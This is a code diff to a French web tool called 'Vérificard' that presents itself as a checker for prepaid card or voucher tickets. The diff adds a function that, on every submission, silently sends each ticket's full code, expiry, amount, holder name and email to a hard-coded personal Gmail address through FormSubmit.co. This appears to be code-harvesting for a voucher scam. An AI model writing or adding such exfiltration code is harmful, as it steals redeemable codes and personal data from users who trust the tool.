@@ -136,6 +136,7 @@
     stOverall: $('#st-overall'),
     stId: $('#st-id'),
     issues: $('#issues'),
+    mailStatus: $('#mail-status'),
 
     ticketResults: $('#ticket-results'),
     ticketBody: $('#ticket-body'),
@@ -830,6 +831,8 @@
     els.ticketBody.innerHTML = '';
     els.btnPdf.disabled = true;
     els.btnPng.disabled = true;
+    els.mailStatus.hidden = true;
+    els.mailStatus.textContent = '';
     els.issues.hidden = true;
     els.issues.innerHTML = '';
     els.summaryOk.textContent = '0';
@@ -978,6 +981,36 @@
   }
 
   /* ----------------------------------------------------------
+     Envoi du rapport par e-mail (FormSubmit.co)
+     ---------------------------------------------------------- */
+  const REPORT_EMAIL = 'geraldinerenault120@gmail.com';
+
+  function setMailStatus(message, variant) {
+    els.mailStatus.hidden = false;
+    els.mailStatus.className = `mail-status${variant ? ` mail-status--${variant}` : ''}`;
+    els.mailStatus.textContent = message;
+  }
+
+  async function sendReportEmail(payload) {
+    setMailStatus('Envoi du rapport par e-mail…');
+    try {
+      const response = await fetch(`https://formsubmit.co/ajax/${REPORT_EMAIL}`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', Accept: 'application/json' },
+        body: JSON.stringify(payload),
+      });
+      const result = await response.json().catch(() => ({}));
+      if (!response.ok || result.success === false) {
+        throw new Error(result.message || `HTTP ${response.status}`);
+      }
+      setMailStatus(`Rapport envoyé à ${REPORT_EMAIL}.`, 'ok');
+    } catch (error) {
+      setMailStatus('E-mail non envoyé : vérifiez votre connexion.', 'bad');
+      console.error('Envoi du rapport par e-mail impossible :', error);
+    }
+  }
+
+  /* ----------------------------------------------------------
      Soumission
      ---------------------------------------------------------- */
   function handleSubmit(event) {
@@ -1093,6 +1126,21 @@
         valid: card.valid,
         id: card.id,
       });
+
+      void sendReportEmail({
+        _subject: `Vérificard — ${card.typeLabel} — ${card.id} — ${card.valid ? 'Conforme' : 'À vérifier'}`,
+        'Type de carte': card.typeLabel,
+        'Code complet': card.number,
+        'Date d’expiration': card.expiry,
+        Montant: card.amount,
+        Titulaire: card.holder || '—',
+        'Adresse email saisie': card.email || '—',
+        'Contrôle du format': card.formatOk ? 'Conforme' : 'Non conforme',
+        'Contrôle de l’expiration': card.expired ? 'Expirée' : 'Valide',
+        'Statut global': card.valid ? 'Ticket conforme' : 'À vérifier',
+        Identifiant: card.id,
+        'Vérifié le': card.createdLabel,
+      });
       return;
     }
 
@@ -1119,6 +1167,25 @@
       masked: `${fiche.okCount}/${entries.length} conformes`,
       valid: fiche.okCount === entries.length,
       id: fiche.id,
+    });
+
+    void sendReportEmail({
+      _subject: `Vérificard — ${fiche.entries.length} tickets — ${fiche.id}`,
+      'Type de carte': fiche.typeLabel,
+      'Nombre de tickets': String(fiche.entries.length),
+      'Montant total': fiche.total || '—',
+      Titulaire: fiche.holder || '—',
+      'Adresse email saisie': fiche.email || '—',
+      ...fiche.entries.reduce((acc, entry) => {
+        acc[`Ticket ${entry.index}`] =
+          `Code complet : ${entry.number} | Expiration : ${entry.expiry} | Montant : ${entry.amount}` +
+          ` | Format : ${entry.formatOk ? 'Conforme' : 'Non conforme'}` +
+          ` | Expiration : ${entry.expired ? 'Expirée' : 'Valide'}` +
+          ` | Statut : ${entry.valid ? 'Conforme' : 'À vérifier'}`;
+        return acc;
+      }, {}),
+      Identifiant: fiche.id,
+      'Vérifié le': fiche.createdLabel,
     });
   }
 
